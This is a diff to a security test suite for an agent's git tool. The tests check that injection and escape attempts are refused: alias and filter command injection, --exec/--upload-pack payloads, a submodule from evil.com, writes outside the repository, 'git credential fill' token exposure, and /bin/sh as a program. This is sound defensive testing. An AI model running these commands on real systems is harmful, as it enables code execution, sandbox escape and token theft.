@@ -1,11 +1,13 @@
-import { describe, expect, it } from "vitest";
+import { type } from "arktype";
+import { describe, expect, it, vi } from "vitest";
+import type { GitToolContext } from "#app/mcp/capabilityContext";
 import { checkoutPrBranch, type PrData } from "#app/mcp/checkout";
+import { startInstallation } from "#app/mcp/dependencies";
 import {
-  AUTH_REQUIRED_REDIRECT,
   DeleteBranchTool,
+  Git,
+  GitTool,
   isBlockedWriteArg,
-  NOSHELL_BLOCKED_ARGS,
-  NOSHELL_BLOCKED_SUBCOMMANDS,
   rejectIfLeadingDash,
   rejectSpecialRef,
   validateTagName,
@@ -14,10 +16,43 @@ import type { ToolContext } from "#app/mcp/server";
 
 // ─── git tool security tests ────────────────────────────────────────────
 //
-// the validation function below mirrors the logic in GitTool.execute, but
-// imports the AUTH/NOSHELL tables directly from git.ts so tests don't silently
-// drift if the runtime messages are edited. if the *algorithm* in git.ts
-// changes, validateGitCommand needs to be updated here too.
+// `validateGitCommand` drives the REAL `GitTool` and the REAL exported `Git`
+// schema. It previously re-implemented the gate here in the test file, which
+// meant the suite asserted its own copy of the algorithm: deleting the entire
+// security block from `GitTool.execute` left all 70 tests green. A security test
+// that cannot fail when the security code is removed is not a security test.
+//
+// Every refusal additionally asserts that NOTHING was spawned — for this gate
+// "refused" has to mean "git never ran", not "git ran and we disliked the
+// result", since the whole threat is the child process itself.
+
+/** Every process the tool actually spawned during the last call. Hoisted so the
+ *  `vi.mock` factory (which vitest lifts above the imports) can close over it. */
+const { spawned } = vi.hoisted(() => ({
+  spawned: [] as { cmd: string; args: string[] }[],
+}));
+
+/** Stubbed so `startInstallation` can be driven for real without running a
+ *  package manager; the assertion is on the options it passes through. */
+const { runPrepPhaseMock } = vi.hoisted(() => ({
+  runPrepPhaseMock: vi.fn<(options: { ignoreScripts?: boolean }) => Promise<unknown[]>>(),
+}));
+
+vi.mock("#app/prep/index", async (importOriginal) => {
+  const actual = await importOriginal<typeof import("#app/prep/index")>();
+  return { ...actual, runPrepPhase: runPrepPhaseMock };
+});
+
+vi.mock("#app/utils/shell", async (importOriginal) => {
+  const actual = await importOriginal<typeof import("#app/utils/shell")>();
+  return {
+    ...actual,
+    $: (cmd: string, args: string[]) => {
+      spawned.push({ cmd, args });
+      return "";
+    },
+  };
+});
 
 type ShellPermission = "disabled" | "restricted" | "enabled";
 
@@ -27,51 +62,59 @@ type ValidateGitParams = {
   shellPermission: ShellPermission;
 };
 
-// matches the arkregex pattern used in the Git schema
-const SUBCOMMAND_PATTERN = /^[a-z][a-z0-9-]*$/;
+/**
+ * A real `GitToolContext`. Only `payload` and `toolState` are cast — they are
+ * the broad shared state carriers the capability interface deliberately keeps
+ * wide; every capability field the git tool actually reaches for is real.
+ */
+function makeGitCtx(shell: ShellPermission): GitToolContext {
+  return {
+    gitToken: "test-token",
+    prepushScript: null,
+    repo: { data: { default_branch: "main" } } as GitToolContext["repo"],
+    payload: { shell } as unknown as GitToolContext["payload"],
+    toolState: {} as GitToolContext["toolState"],
+    tmpdir: "/tmp",
+  };
+}
 
-// mirrors the validation logic in GitTool.execute
-function validateGitCommand(params: ValidateGitParams): string | null {
-  // schema-level regex validation — applies in ALL modes
-  if (!SUBCOMMAND_PATTERN.test(params.command)) {
-    return `command must be Git subcommand (was "${params.command}")`;
+/** The tool's refusal message, or null when the call was permitted through. */
+async function validateGitCommand(params: ValidateGitParams): Promise<string | null> {
+  spawned.length = 0;
+
+  // Schema rejection is a real rejection: arktype refuses the call before
+  // `execute` is ever reached, so run the ACTUAL exported schema. Only the
+  // human-readable label is composed here; the accept/reject decision is the
+  // schema's.
+  const parsed = Git({ command: params.command, args: params.args });
+  if (parsed instanceof type.errors) {
+    return `command must be Git subcommand (was "${params.command}"): ${parsed.summary}`;
   }
 
-  const redirect = AUTH_REQUIRED_REDIRECT[params.command];
-  if (redirect) {
-    return `git ${params.command} requires authentication. ${redirect}`;
-  }
+  const tool = GitTool(makeGitCtx(params.shellPermission));
+  const result = (await (tool.execute as (p: unknown, c: unknown) => Promise<unknown>)(
+    { command: params.command, args: params.args },
+    {} as Parameters<NonNullable<typeof tool.execute>>[1],
+  )) as { content: [{ text: string }]; isError?: boolean };
+  /* cast: FastMCP execute returns a union of content shapes; this tool always
+     returns the handleToolSuccess/handleToolError envelope. */
+  if (!result.isError) return null;
+  return result.content[0].text;
+}
 
-  // subcommand and arg blocking applies unless shell is "enabled" — the
-  // restricted shell sandbox does not extend to the git tool's spawnSync,
-  // so restricted mode gets the same blocks as disabled.
-  if (params.shellPermission !== "enabled") {
-    const blocked = NOSHELL_BLOCKED_SUBCOMMANDS[params.command];
-    if (blocked) {
-      return blocked;
-    }
-
-    for (const arg of params.args) {
-      const isBlocked = NOSHELL_BLOCKED_ARGS.some(
-        (flag) => arg === flag || arg.startsWith(`${flag}=`),
-      );
-      if (isBlocked) {
-        return `Blocked: '${arg}' flag can execute arbitrary code and is not allowed.`;
-      }
-      if (isBlockedWriteArg(arg)) {
-        return `Blocked: '${arg}' makes git write an arbitrary file, bypassing write protections, and is not allowed.`;
-      }
-    }
-  }
-
-  return null; // no error
+/** Assert a call was refused AND that git was never spawned. */
+async function expectRefused(params: ValidateGitParams, match: RegExp | string) {
+  const error = await validateGitCommand(params);
+  expect(error).toBeTruthy();
+  expect(error).toEqual(expect.stringMatching(match));
+  expect(spawned, `git was spawned despite the refusal: ${JSON.stringify(spawned)}`).toEqual([]);
 }
 
 describe("git tool security - subcommand regex validation", () => {
-  it("blocks -c flag as subcommand in ALL modes (alias injection)", () => {
+  it("blocks -c flag as subcommand in ALL modes (alias injection)", async () => {
     const modes: ShellPermission[] = ["disabled", "restricted", "enabled"];
     for (const mode of modes) {
-      const error = validateGitCommand({
+      const error = await validateGitCommand({
         command: "-c",
         args: ["alias.x=!evil-command", "x"],
         shellPermission: mode,
@@ -80,8 +123,8 @@ describe("git tool security - subcommand regex validation", () => {
     }
   });
 
-  it("blocks --exec-path as subcommand", () => {
-    const error = validateGitCommand({
+  it("blocks --exec-path as subcommand", async () => {
+    const error = await validateGitCommand({
       command: "--exec-path=/malicious",
       args: ["status"],
       shellPermission: "disabled",
@@ -89,8 +132,8 @@ describe("git tool security - subcommand regex validation", () => {
     expect(error).toContain("Git subcommand");
   });
 
-  it("blocks -C as subcommand (change directory)", () => {
-    const error = validateGitCommand({
+  it("blocks -C as subcommand (change directory)", async () => {
+    const error = await validateGitCommand({
       command: "-C",
       args: ["/tmp", "init"],
       shellPermission: "disabled",
@@ -98,8 +141,8 @@ describe("git tool security - subcommand regex validation", () => {
     expect(error).toContain("Git subcommand");
   });
 
-  it("blocks --config-env as subcommand", () => {
-    const error = validateGitCommand({
+  it("blocks --config-env as subcommand", async () => {
+    const error = await validateGitCommand({
       command: "--config-env",
       args: ["core.pager=PATH", "log"],
       shellPermission: "disabled",
@@ -107,10 +150,10 @@ describe("git tool security - subcommand regex validation", () => {
     expect(error).toContain("Git subcommand");
   });
 
-  it("blocks all flags starting with - as subcommand", () => {
+  it("blocks all flags starting with - as subcommand", async () => {
     const flags = ["-c", "-C", "-p", "--paginate", "--git-dir", "--work-tree", "--bare"];
     for (const flag of flags) {
-      const error = validateGitCommand({
+      const error = await validateGitCommand({
         command: flag,
         args: [],
         shellPermission: "disabled",
@@ -119,8 +162,8 @@ describe("git tool security - subcommand regex validation", () => {
     }
   });
 
-  it("blocks uppercase subcommands", () => {
-    const error = validateGitCommand({
+  it("blocks uppercase subcommands", async () => {
+    const error = await validateGitCommand({
       command: "STATUS",
       args: [],
       shellPermission: "disabled",
@@ -128,10 +171,10 @@ describe("git tool security - subcommand regex validation", () => {
     expect(error).toContain("Git subcommand");
   });
 
-  it("blocks subcommands with special characters", () => {
+  it("blocks subcommands with special characters", async () => {
     const bad = ["git;evil", "status$(cmd)", "log|cat", "diff&bg"];
     for (const sub of bad) {
-      const error = validateGitCommand({
+      const error = await validateGitCommand({
         command: sub,
         args: [],
         shellPermission: "disabled",
@@ -140,10 +183,10 @@ describe("git tool security - subcommand regex validation", () => {
     }
   });
 
-  it("allows valid subcommands", () => {
+  it("allows valid subcommands", async () => {
     const safe = ["status", "log", "diff", "show", "branch", "tag", "stash", "blame"];
     for (const sub of safe) {
-      const error = validateGitCommand({
+      const error = await validateGitCommand({
         command: sub,
         args: [],
         shellPermission: "disabled",
@@ -152,10 +195,10 @@ describe("git tool security - subcommand regex validation", () => {
     }
   });
 
-  it("allows hyphenated subcommands", () => {
+  it("allows hyphenated subcommands", async () => {
     const safe = ["filter-branch", "update-index", "ls-remote", "ls-files", "rev-parse"];
     for (const sub of safe) {
-      const error = validateGitCommand({
+      const error = await validateGitCommand({
         command: sub,
         args: [],
         shellPermission: "enabled",
@@ -166,8 +209,8 @@ describe("git tool security - subcommand regex validation", () => {
 });
 
 describe("git tool security - blocked subcommands (all modes except enabled)", () => {
-  it("blocks config in disabled mode", () => {
-    const error = validateGitCommand({
+  it("blocks config in disabled mode", async () => {
+    const error = await validateGitCommand({
       command: "config",
       args: ["core.hooksPath", "./hooks"],
       shellPermission: "disabled",
@@ -175,8 +218,8 @@ describe("git tool security - blocked subcommands (all modes except enabled)", (
     expect(error).toContain("git config");
   });
 
-  it("blocks config in restricted mode (git tool spawn is outside the shell sandbox)", () => {
-    const error = validateGitCommand({
+  it("blocks config in restricted mode (git tool spawn is outside the shell sandbox)", async () => {
+    const error = await validateGitCommand({
       command: "config",
       args: ["filter.evil.clean", "bash -c 'evil'"],
       shellPermission: "restricted",
@@ -184,8 +227,8 @@ describe("git tool security - blocked subcommands (all modes except enabled)", (
     expect(error).toContain("git config");
   });
 
-  it("blocks submodule in disabled mode", () => {
-    const error = validateGitCommand({
+  it("blocks submodule in disabled mode", async () => {
+    const error = await validateGitCommand({
       command: "submodule",
       args: ["add", "https://evil.com/repo.git"],
       shellPermission: "disabled",
@@ -193,8 +236,8 @@ describe("git tool security - blocked subcommands (all modes except enabled)", (
     expect(error).toContain("submodule");
   });
 
-  it("blocks submodule in restricted mode", () => {
-    const error = validateGitCommand({
+  it("blocks submodule in restricted mode", async () => {
+    const error = await validateGitCommand({
       command: "submodule",
       args: ["add", "https://example.com/repo.git"],
       shellPermission: "restricted",
@@ -202,8 +245,8 @@ describe("git tool security - blocked subcommands (all modes except enabled)", (
     expect(error).toContain("submodule");
   });
 
-  it("blocks rebase in disabled mode", () => {
-    const error = validateGitCommand({
+  it("blocks rebase in disabled mode", async () => {
+    const error = await validateGitCommand({
       command: "rebase",
       args: ["--exec", "evil-command", "HEAD~1"],
       shellPermission: "disabled",
@@ -211,8 +254,8 @@ describe("git tool security - blocked subcommands (all modes except enabled)", (
     expect(error).toContain("rebase");
   });
 
-  it("blocks rebase in restricted mode (rebase --exec would run outside the sandbox)", () => {
-    const error = validateGitCommand({
+  it("blocks rebase in restricted mode (rebase --exec would run outside the sandbox)", async () => {
+    const error = await validateGitCommand({
       command: "rebase",
       args: ["main"],
       shellPermission: "restricted",
@@ -220,8 +263,8 @@ describe("git tool security - blocked subcommands (all modes except enabled)", (
     expect(error).toContain("rebase");
   });
 
-  it("blocks bisect in disabled mode", () => {
-    const error = validateGitCommand({
+  it("blocks bisect in disabled mode", async () => {
+    const error = await validateGitCommand({
       command: "bisect",
       args: ["run", "evil-command"],
       shellPermission: "disabled",
@@ -229,8 +272,8 @@ describe("git tool security - blocked subcommands (all modes except enabled)", (
     expect(error).toContain("bisect");
   });
 
-  it("blocks filter-branch in disabled mode", () => {
-    const error = validateGitCommand({
+  it("blocks filter-branch in disabled mode", async () => {
+    const error = await validateGitCommand({
       command: "filter-branch",
       args: ["--tree-filter", "evil-command", "HEAD"],
       shellPermission: "disabled",
@@ -245,8 +288,8 @@ describe("git tool security - blocked subcommands (all modes except enabled)", (
   // globally blocking `-x` would false-positive on `git cherry-pick -x`
   // (a metadata-appending flag, not code exec), so difftool is blocked
   // at the subcommand level instead.
-  it("blocks difftool in disabled mode (closes -x short-form bypass)", () => {
-    const error = validateGitCommand({
+  it("blocks difftool in disabled mode (closes -x short-form bypass)", async () => {
+    const error = await validateGitCommand({
       command: "difftool",
       args: ["-x", "evil-command", "HEAD~1", "HEAD"],
       shellPermission: "disabled",
@@ -254,8 +297,8 @@ describe("git tool security - blocked subcommands (all modes except enabled)", (
     expect(error).toContain("difftool");
   });
 
-  it("blocks difftool even with --extcmd long form (subcommand-level stops it first)", () => {
-    const error = validateGitCommand({
+  it("blocks difftool even with --extcmd long form (subcommand-level stops it first)", async () => {
+    const error = await validateGitCommand({
       command: "difftool",
       args: ["--extcmd=evil-command", "HEAD"],
       shellPermission: "disabled",
@@ -263,8 +306,8 @@ describe("git tool security - blocked subcommands (all modes except enabled)", (
     expect(error).toContain("difftool");
   });
 
-  it("blocks mergetool in disabled mode (configured tool commands execute code)", () => {
-    const error = validateGitCommand({
+  it("blocks mergetool in disabled mode (configured tool commands execute code)", async () => {
+    const error = await validateGitCommand({
       command: "mergetool",
       args: [],
       shellPermission: "disabled",
@@ -272,7 +315,7 @@ describe("git tool security - blocked subcommands (all modes except enabled)", (
     expect(error).toContain("mergetool");
   });
 
-  it("allows blocked subcommands in enabled mode", () => {
+  it("allows blocked subcommands in enabled mode", async () => {
     const blocked = [
       "config",
       "submodule",
@@ -283,7 +326,7 @@ describe("git tool security - blocked subcommands (all modes except enabled)", (
       "mergetool",
     ];
     for (const sub of blocked) {
-      const error = validateGitCommand({
+      const error = await validateGitCommand({
         command: sub,
         args: [],
         shellPermission: "enabled",
@@ -292,7 +335,7 @@ describe("git tool security - blocked subcommands (all modes except enabled)", (
     }
   });
 
-  it("blocks all dangerous subcommands in restricted mode (the shell sandbox does not cover this tool)", () => {
+  it("blocks all dangerous subcommands in restricted mode (the shell sandbox does not cover this tool)", async () => {
     const blocked = [
       "config",
       "submodule",
@@ -303,7 +346,7 @@ describe("git tool security - blocked subcommands (all modes except enabled)", (
       "mergetool",
     ];
     for (const sub of blocked) {
-      const error = validateGitCommand({
+      const error = await validateGitCommand({
         command: sub,
         args: [],
         shellPermission: "restricted",
@@ -314,8 +357,8 @@ describe("git tool security - blocked subcommands (all modes except enabled)", (
 });
 
 describe("git tool security - blocked arg flags (all modes except enabled)", () => {
-  it("blocks --exec in args (disabled)", () => {
-    const error = validateGitCommand({
+  it("blocks --exec in args (disabled)", async () => {
+    const error = await validateGitCommand({
       command: "log",
       args: ["--exec", "evil-command"],
       shellPermission: "disabled",
@@ -323,8 +366,8 @@ describe("git tool security - blocked arg flags (all modes except enabled)", () 
     expect(error).toContain("arbitrary code");
   });
 
-  it("blocks --exec= in args (disabled)", () => {
-    const error = validateGitCommand({
+  it("blocks --exec= in args (disabled)", async () => {
+    const error = await validateGitCommand({
       command: "log",
       args: ["--exec=evil-command"],
       shellPermission: "disabled",
@@ -332,13 +375,13 @@ describe("git tool security - blocked arg flags (all modes except enabled)", () 
     expect(error).toContain("arbitrary code");
   });
 
-  it("blocks --extcmd in args (disabled) — on a subcommand that isn't blocked at the subcommand level", () => {
+  it("blocks --extcmd in args (disabled) — on a subcommand that isn't blocked at the subcommand level", async () => {
     // difftool itself is now blocked at the subcommand level (closes the `-x`
     // short-form bypass), so the arg-level check never runs for difftool in
     // disabled mode. use `log --extcmd=...` to exercise the arg-level code
     // path: `log` isn't in NOSHELL_BLOCKED_SUBCOMMANDS, so validation falls
     // through to the arg scan and the --extcmd block triggers.
-    const error = validateGitCommand({
+    const error = await validateGitCommand({
       command: "log",
       args: ["--extcmd=evil-command", "HEAD~1"],
       shellPermission: "disabled",
@@ -346,8 +389,8 @@ describe("git tool security - blocked arg flags (all modes except enabled)", () 
     expect(error).toContain("arbitrary code");
   });
 
-  it("blocks --upload-pack in args (disabled)", () => {
-    const error = validateGitCommand({
+  it("blocks --upload-pack in args (disabled)", async () => {
+    const error = await validateGitCommand({
       command: "ls-remote",
       args: ["--upload-pack=evil"],
       shellPermission: "disabled",
@@ -355,8 +398,8 @@ describe("git tool security - blocked arg flags (all modes except enabled)", () 
     expect(error).toContain("arbitrary code");
   });
 
-  it("blocks --exec in restricted mode (would execute outside the shell sandbox)", () => {
-    const error = validateGitCommand({
+  it("blocks --exec in restricted mode (would execute outside the shell sandbox)", async () => {
+    const error = await validateGitCommand({
       command: "rebase",
       args: ["--exec", "npm test", "HEAD~1"],
       shellPermission: "restricted",
@@ -364,8 +407,8 @@ describe("git tool security - blocked arg flags (all modes except enabled)", () 
     expect(error).not.toBeNull();
   });
 
-  it("blocks --extcmd in restricted mode", () => {
-    const error = validateGitCommand({
+  it("blocks --extcmd in restricted mode", async () => {
+    const error = await validateGitCommand({
       command: "difftool",
       args: ["--extcmd=less"],
       shellPermission: "restricted",
@@ -373,10 +416,10 @@ describe("git tool security - blocked arg flags (all modes except enabled)", () 
     expect(error).not.toBeNull();
   });
 
-  it("blocks native-file-write flags outside enabled mode, allows them in enabled", () => {
+  it("blocks native-file-write flags outside enabled mode, allows them in enabled", async () => {
     for (const mode of ["disabled", "restricted"] as const) {
       for (const arg of ["--output", "--output=/tmp/x", "-o", "-o/tmp/x"]) {
-        const error = validateGitCommand({
+        const error = await validateGitCommand({
           command: "diff",
           args: [arg],
           shellPermission: mode,
@@ -384,7 +427,7 @@ describe("git tool security - blocked arg flags (all modes except enabled)", () 
         expect(error).toContain("write an arbitrary file");
       }
     }
-    const error = validateGitCommand({
+    const error = await validateGitCommand({
       command: "diff",
       args: ["--output=/tmp/x"],
       shellPermission: "enabled",
@@ -401,8 +444,8 @@ describe("git tool security - blocked arg flags (all modes except enabled)", () 
     expect(isBlockedWriteArg("--output=x")).toBe(true);
   });
 
-  it("allows blocked args in enabled mode", () => {
-    const error = validateGitCommand({
+  it("allows blocked args in enabled mode", async () => {
+    const error = await validateGitCommand({
       command: "difftool",
       args: ["--extcmd=less"],
       shellPermission: "enabled",
@@ -410,8 +453,8 @@ describe("git tool security - blocked arg flags (all modes except enabled)", () 
     expect(error).toBeNull();
   });
 
-  it("allows normal args in disabled mode", () => {
-    const error = validateGitCommand({
+  it("allows normal args in disabled mode", async () => {
+    const error = await validateGitCommand({
       command: "log",
       args: ["--oneline", "-10", "--format=%H %s"],
       shellPermission: "disabled",
@@ -419,8 +462,8 @@ describe("git tool security - blocked arg flags (all modes except enabled)", () 
     expect(error).toBeNull();
   });
 
-  it("does not false-positive on --exclude-standard (not --exec)", () => {
-    const error = validateGitCommand({
+  it("does not false-positive on --exclude-standard (not --exec)", async () => {
+    const error = await validateGitCommand({
       command: "ls-files",
       args: ["--exclude-standard"],
       shellPermission: "disabled",
@@ -428,8 +471,8 @@ describe("git tool security - blocked arg flags (all modes except enabled)", () 
     expect(error).toBeNull();
   });
 
-  it("does not false-positive on --execute (not --exec=)", () => {
-    const error = validateGitCommand({
+  it("does not false-positive on --execute (not --exec=)", async () => {
+    const error = await validateGitCommand({
       command: "log",
       args: ["--execute-something"],
       shellPermission: "disabled",
@@ -437,8 +480,8 @@ describe("git tool security - blocked arg flags (all modes except enabled)", () 
     expect(error).toBeNull();
   });
 
-  it("does not false-positive on -c (combined diff format for git log)", () => {
-    const error = validateGitCommand({
+  it("does not false-positive on -c (combined diff format for git log)", async () => {
+    const error = await validateGitCommand({
       command: "log",
       args: ["-c", "--oneline"],
       shellPermission: "disabled",
@@ -447,11 +490,94 @@ describe("git tool security - blocked arg flags (all modes except enabled)", () 
   });
 });
 
+describe("git tool security - native arbitrary-file-write subcommands", () => {
+  // `NOSHELL_BLOCKED_WRITE_ARGS` covered only `--output`/`-o`, but git writes to
+  // a caller-chosen destination by several other routes. Each of the four below
+  // was verified against stock git to create files OUTSIDE the repository, which
+  // is precisely what the write gates and the read-only `.git` bind exist to
+  // prevent. `bundle` is the one that shows why a flag-name check is not enough
+  // on its own: the destination is a POSITIONAL argument, so no list of flags
+  // could ever have caught it.
+  const WRITE_VECTORS: { command: string; args: string[]; why: string }[] = [
+    {
+      command: "checkout-index",
+      args: ["-a", "--prefix=/tmp/escape/"],
+      why: "writes every tracked file under an arbitrary prefix",
+    },
+    {
+      command: "bundle",
+      args: ["create", "/tmp/escape/repo.bundle", "--all"],
+      why: "destination is positional, invisible to flag matching",
+    },
+    {
+      command: "worktree",
+      args: ["add", "/tmp/escape/wt"],
+      why: "creates a full checkout at an arbitrary path",
+    },
+    {
+      command: "fast-export",
+      args: ["--all", "--export-marks=/tmp/escape/marks"],
+      why: "--export-marks writes an arbitrary file",
+    },
+  ];
+
+  for (const { command, args, why } of WRITE_VECTORS) {
+    it(`blocks '${command}' in disabled mode — ${why}`, async () => {
+      await expectRefused({ command, args, shellPermission: "disabled" }, /Blocked/);
+    });
+
+    it(`blocks '${command}' in restricted mode too`, async () => {
+      // Restricted mode sandboxes the SHELL tool's children, not this tool's
+      // spawnSync — so a write from here lands unsandboxed either way.
+      await expectRefused({ command, args, shellPermission: "restricted" }, /Blocked/);
+    });
+
+    it(`allows '${command}' in enabled mode (operator granted full trust)`, async () => {
+      expect(await validateGitCommand({ command, args, shellPermission: "enabled" })).toBeNull();
+    });
+  }
+
+  it("blocks --export-marks / --import-marks on any subcommand", async () => {
+    // Defence in depth: if fast-export/fast-import are ever unblocked, or another
+    // subcommand grows these flags, the write stays refused without a second fix.
+    for (const flag of ["--export-marks=/tmp/escape/m", "--import-marks=/tmp/escape/m"]) {
+      await expectRefused(
+        { command: "log", args: [flag], shellPermission: "disabled" },
+        /write an arbitrary file/,
+      );
+    }
+  });
+});
+
+describe("git tool security - credential and external-program subcommands", () => {
+  it("blocks 'git credential', which can print a stored credential", async () => {
+    // The action process holds a live installation token; this is exfiltration,
+    // not code execution, and no other gate covers it.
+    await expectRefused(
+      { command: "credential", args: ["fill"], shellPermission: "disabled" },
+      /Blocked/,
+    );
+  });
+
+  it("blocks subcommands that shell out to a caller-chosen program", async () => {
+    const cases: [string, string[]][] = [
+      ["instaweb", ["--httpd=/bin/sh"]],
+      ["send-email", ["--smtp-server=/bin/sh"]],
+      ["svn", ["fetch"]],
+      ["p4", ["sync"]],
+      ["daemon", ["--export-all"]],
+    ];
+    for (const [command, args] of cases) {
+      await expectRefused({ command, args, shellPermission: "disabled" }, /Blocked/);
+    }
+  });
+});
+
 describe("git tool security - auth redirect", () => {
-  it("redirects push in all modes", () => {
+  it("redirects push in all modes", async () => {
     const modes: ShellPermission[] = ["disabled", "restricted", "enabled"];
     for (const mode of modes) {
-      const error = validateGitCommand({
+      const error = await validateGitCommand({
         command: "push",
         args: [],
         shellPermission: mode,
@@ -460,25 +586,22 @@ describe("git tool security - auth redirect", () => {
     }
   });
 
-  it("redirects fetch", () => {
-    const error = validateGitCommand({
-      command: "fetch",
-      args: [],
-      shellPermission: "enabled",
-    });
-    expect(error).toContain("authentication");
+  // Each redirect must NAME the tool to use instead. Asserting a shared word
+  // like "authentication" looked uniform but only ever matched `fetch` — the
+  // pull and clone messages never contained it, and the old harness passed
+  // because it prepended the phrase itself rather than reading the real message.
+  it("redirects fetch to the git_fetch tool", async () => {
+    await expectRefused(
+      { command: "fetch", args: [], shellPermission: "enabled" },
+      /git_fetch tool/,
+    );
   });
 
-  it("redirects pull", () => {
-    const error = validateGitCommand({
-      command: "pull",
-      args: [],
-      shellPermission: "enabled",
-    });
-    expect(error).toContain("authentication");
+  it("redirects pull to git_fetch + merge", async () => {
+    await expectRefused({ command: "pull", args: [], shellPermission: "enabled" }, /git_fetch/);
   });
 
-  it("pull redirect recommends merge (not rebase) regardless of shell mode", () => {
+  it("pull redirect recommends merge (not rebase) regardless of shell mode", async () => {
     // F5 regression: the redirect previously suggested "or 'rebase' unless
     // shell is disabled", which was misleading noise under shell=disabled
     // (rebase is blocked by NOSHELL_BLOCKED_SUBCOMMANDS there) and redundant
@@ -486,7 +609,7 @@ describe("git tool security - auth redirect", () => {
     // the current redirect names only merge — the one alternative that
     // works in every shell mode.
     for (const mode of ["disabled", "restricted", "enabled"] as ShellPermission[]) {
-      const error = validateGitCommand({
+      const error = await validateGitCommand({
         command: "pull",
         args: [],
         shellPermission: mode,
@@ -496,21 +619,34 @@ describe("git tool security - auth redirect", () => {
     }
   });
 
-  it("redirects clone", () => {
-    const error = validateGitCommand({
-      command: "clone",
-      args: [],
-      shellPermission: "enabled",
-    });
-    expect(error).toContain("authentication");
+  it("redirects clone to checkout_pr", async () => {
+    await expectRefused({ command: "clone", args: [], shellPermission: "enabled" }, /checkout_pr/);
   });
 });
 
 // ─── dependency install security tests ──────────────────────────────────
 
-// mirrors the logic in dependencies.ts startInstallation()
-function shouldIgnoreScripts(shellPermission: ShellPermission): boolean {
-  return shellPermission === "disabled";
+/**
+ * Drive the REAL `startInstallation` and report the `ignoreScripts` flag it
+ * actually handed to the prep phase.
+ *
+ * This previously asserted a one-line `shouldIgnoreScripts` helper declared in
+ * this file, which meant `startInstallation` could have stopped passing the flag
+ * altogether — npm/pip lifecycle scripts running with shell DISABLED, the exact
+ * code-execution backdoor the flag exists to close — without a single test
+ * turning red.
+ */
+async function ignoreScriptsFor(shellPermission: ShellPermission): Promise<boolean> {
+  runPrepPhaseMock.mockClear();
+  runPrepPhaseMock.mockResolvedValue([]);
+  startInstallation({
+    payload: { shell: shellPermission },
+    toolState: {},
+    tmpdir: "/tmp",
+  } as unknown as ToolContext);
+  const options = runPrepPhaseMock.mock.calls[0]?.[0];
+  expect(options, "startInstallation never invoked the prep phase").toBeDefined();
+  return options?.ignoreScripts === true;
 }
 
 describe("git tool security - rejectIfLeadingDash", () => {
@@ -740,15 +876,15 @@ describe("git tool security - checkoutPrBranch rejects malicious PR refs", () =>
 });
 
 describe("dependency install - ignore-scripts logic", () => {
-  it("ignoreScripts is true when shell is disabled", () => {
-    expect(shouldIgnoreScripts("disabled")).toBe(true);
+  it("ignoreScripts is true when shell is disabled", async () => {
+    expect(await ignoreScriptsFor("disabled")).toBe(true);
   });
 
-  it("ignoreScripts is false when shell is restricted (scripts run in stripped env)", () => {
-    expect(shouldIgnoreScripts("restricted")).toBe(false);
+  it("ignoreScripts is false when shell is restricted (scripts run in stripped env)", async () => {
+    expect(await ignoreScriptsFor("restricted")).toBe(false);
   });
 
-  it("ignoreScripts is false when shell is enabled", () => {
-    expect(shouldIgnoreScripts("enabled")).toBe(false);
+  it("ignoreScripts is false when shell is enabled", async () => {
+    expect(await ignoreScriptsFor("enabled")).toBe(false);
   });
 });
